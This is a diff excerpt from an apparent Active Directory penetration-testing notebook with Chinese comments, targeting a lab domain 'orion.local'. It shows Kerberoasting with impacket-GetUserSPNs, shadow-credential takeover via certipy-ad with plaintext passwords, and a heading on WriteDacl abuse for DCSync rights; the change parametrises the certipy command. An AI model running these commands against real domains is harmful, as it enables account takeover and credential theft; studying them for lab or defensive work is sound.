@@ -2374,7 +2374,7 @@ impacket-GetUserSPNs orion.local/b.williams:'williams123' -dc-ip 10.0.0.5 -reque
 
 这是另一种方法 （高效）
 certipy-ad shadow auto -u 's.mitchell@orion.local' -p 'NewPass123!' -account 'm.white' -dc-ip 10.0.0.5
-certipy-ad shadow auto -u "d" -p 'NewPass123!' -account 'm.white' -dc-ip 10.0.0.5
+certipy-ad shadow auto -u "$USER@$DOMAIN" -p $PASS -account "$TUSER" -dc-ip $IP
 
 
 09! WriteDacl | 修改ACL，给自己授予GenericAll / DCSync权限
